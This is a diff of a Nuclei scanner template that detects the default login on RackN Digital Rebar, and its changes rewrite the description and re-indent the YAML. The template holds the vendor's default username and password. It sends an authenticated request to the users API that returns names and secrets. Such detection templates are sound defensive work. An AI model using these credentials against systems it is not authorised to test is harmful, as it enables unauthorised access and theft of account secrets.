@@ -4,10 +4,10 @@ info:
   name: RackN Digital Rebar Default Login
   author: c-sh0
   severity: high
-  description: A RackN Digital Rebar default login was discovered.
+  description: A default login was found for the Digital Rebar system. This allows unauthorized access, risking system compromise. The IT team should immediately change all default credentials to strong, unique passwords.
   reference:
-    - https://docs.rackn.io/en/latest/doc/faq-troubleshooting.html?#what-are-the-default-passwords
-    - https://rackn.com/
+  - https://docs.rackn.io/en/latest/doc/faq-troubleshooting.html?#what-are-the-default-passwords
+  - https://rackn.com/
   classification:
     cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
     cvss-score: 8.3
@@ -17,34 +17,34 @@ info:
   tags: rackn,digitalrebar,default-login,vuln
 
 http:
-  - raw:
-      - |
-        GET /api/v3/users HTTP/1.1
-        Host: {{Hostname}}
-        Authorization: Basic {{base64(username + ':' + password)}}
+- raw:
+  - |
+    GET /api/v3/users HTTP/1.1
+    Host: {{Hostname}}
+    Authorization: Basic {{base64(username + ':' + password)}}
 
-    payloads:
-      username:
-        - rocketskates
-      password:
-        - r0cketsk8ts
-    attack: pitchfork
+  payloads:
+    username:
+    - rocketskates
+    password:
+    - r0cketsk8ts
+  attack: pitchfork
 
-    matchers-condition: and
-    matchers:
-      - type: status
-        status:
-          - 200
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
 
-      - type: regex
-        part: header
-        regex:
-          - '(?i)(X-Drp-)'
+  - type: regex
+    part: header
+    regex:
+    - '(?i)(X-Drp-)'
 
-      - type: word
-        part: body
-        words:
-          - 'Name'
-          - 'Secret'
-        condition: and
+  - type: word
+    part: body
+    words:
+    - 'Name'
+    - 'Secret'
+    condition: and
 # digest: 4a0a0047304502210098edc0b533836fed6ceb4e45ecdca8b24be9dd76a847726b24596fef492d513d022042dd6b846a392ac70930a0b8830489313abe8a292a64e378f97394478e525474:922c64590222798bb761d5b6d8e72950
